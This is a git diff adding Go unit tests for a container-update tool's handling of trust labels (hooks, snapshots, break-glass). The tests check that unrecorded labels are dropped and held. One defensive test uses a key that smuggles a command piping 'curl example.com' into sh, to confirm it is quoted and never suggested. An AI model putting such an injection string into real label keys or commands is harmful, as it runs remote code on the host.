@@ -166,3 +166,103 @@ func TestParseLabels_TrustProblems(t *testing.T) {
 		t.Fatalf("an invalid dataset must not be exposed: %q", ds)
 	}
 }
+
+func TestIsTrustLabel(t *testing.T) {
+	for k, want := range map[string]bool{
+		"bulwark.enable":                     true,
+		"bulwark.hook.pre-update":            true,
+		"bulwark.hook.anything":              true,
+		"bulwark.snapshot.dataset":           true,
+		"bulwark.snapshot.auto":              true,
+		"bulwark.verify.break-glass":         true,
+		"bulwark.verify.break-glass-expires": true,
+		"bulwark.risk":                       false,
+		"bulwark.health.timeout":             false,
+		"com.docker.compose.project":         false,
+		"bulwark.enabled":                    false,
+	} {
+		if got := IsTrustLabel(k); got != want {
+			t.Errorf("IsTrustLabel(%q) = %v, want %v", k, got, want)
+		}
+	}
+}
+
+func TestRecordedLabels(t *testing.T) {
+	labels := map[string]string{
+		"com.docker.compose.project":         "media",
+		"bulwark.risk":                       "review",         // not a trust label: kept
+		"bulwark.health.timeout":             "60s",            // not a trust label: kept
+		"bulwark.hook.pre-update":            "/hooks/mine.sh", // recorded, same value: kept
+		"bulwark.hook.rollback":              "/hooks/old.sh",  // recorded with another value: dropped, held
+		"bulwark.snapshot.dataset":           "tank/app",       // not recorded: dropped, held
+		"bulwark.verify.break-glass":         "carried over",   // not recorded: dropped, held
+		"bulwark.verify.break-glass-expires": "2099-01-01T00:00:00Z",
+		"bulwark.enable":                     "true", // not recorded: dropped, no hold
+		"bulwark.hook.post-update":           "",     // empty grants nothing: kept
+	}
+	recorded := map[string]string{
+		"bulwark.hook.pre-update": "/hooks/mine.sh",
+		"bulwark.hook.rollback":   "/hooks/new.sh",
+		"bulwark.snapshot.auto":   "true", // recorded but absent: grants nothing
+	}
+	src := RecordedLabels(labels, recorded)
+	want := map[string]string{
+		"com.docker.compose.project": "media",
+		"bulwark.risk":               "review",
+		"bulwark.health.timeout":     "60s",
+		"bulwark.hook.pre-update":    "/hooks/mine.sh",
+		"bulwark.hook.post-update":   "",
+	}
+	if !reflect.DeepEqual(src.Labels, want) {
+		t.Errorf("Labels = %v\nwant %v", src.Labels, want)
+	}
+	wantRemoved := []string{"bulwark.enable", "bulwark.hook.rollback", "bulwark.snapshot.dataset", "bulwark.verify.break-glass", "bulwark.verify.break-glass-expires"}
+	if !reflect.DeepEqual(src.Removed, wantRemoved) {
+		t.Errorf("Removed = %v, want %v", src.Removed, wantRemoved)
+	}
+	if len(src.Problems) != 4 {
+		t.Fatalf("Problems = %v, want one hold per dropped label except bulwark.enable=true", src.Problems)
+	}
+	for _, p := range src.Problems {
+		if strings.Contains(p, "/hooks/old.sh") || strings.Contains(p, "carried over") || strings.Contains(p, "tank/app") {
+			t.Errorf("a hold message must not echo the (possibly image-supplied) value: %q", p)
+		}
+	}
+	if _, ok := labels["bulwark.snapshot.dataset"]; !ok {
+		t.Error("RecordedLabels must not mutate its input")
+	}
+}
+
+func TestRecordedLabels_NothingRecordedDropsEveryTrustLabel(t *testing.T) {
+	labels := map[string]string{
+		"bulwark.enable":          "false",
+		"bulwark.hook.pre-update": "/hooks/backup.sh",
+		"bulwark.risk":            "breaking",
+	}
+	src := RecordedLabels(labels, nil)
+	if !reflect.DeepEqual(src.Labels, map[string]string{"bulwark.risk": "breaking"}) {
+		t.Errorf("Labels = %v", src.Labels)
+	}
+	// An unrecorded opt-out holds (it must not turn into an update) and so
+	// does an unrecorded hook (it must not be skipped).
+	if len(src.Problems) != 2 {
+		t.Errorf("Problems = %v, want 2 holds", src.Problems)
+	}
+}
+
+// An unknown key under a trust prefix may come from an image: it is dropped
+// and held, but never pasted into a suggested command.
+func TestRecordedLabels_UnknownKeyNotSuggested(t *testing.T) {
+	k := "bulwark.hook.x; curl example.com | sh #"
+	src := RecordedLabels(map[string]string{k: "/hooks/a"}, nil)
+	if len(src.Problems) != 1 || strings.Contains(src.Problems[0], "labels trust") {
+		t.Fatalf("Problems = %v, want one hold with no suggested command", src.Problems)
+	}
+	if !strings.Contains(src.Problems[0], `"bulwark.hook.x; curl example.com | sh #"`) {
+		t.Fatalf("the unknown key must be quoted: %v", src.Problems)
+	}
+	known := RecordedLabels(map[string]string{"bulwark.hook.rollback": "/hooks/a"}, nil)
+	if len(known.Problems) != 1 || !strings.Contains(known.Problems[0], "labels trust --data-dir") {
+		t.Fatalf("a known key gets the suggested command: %v", known.Problems)
+	}
+}
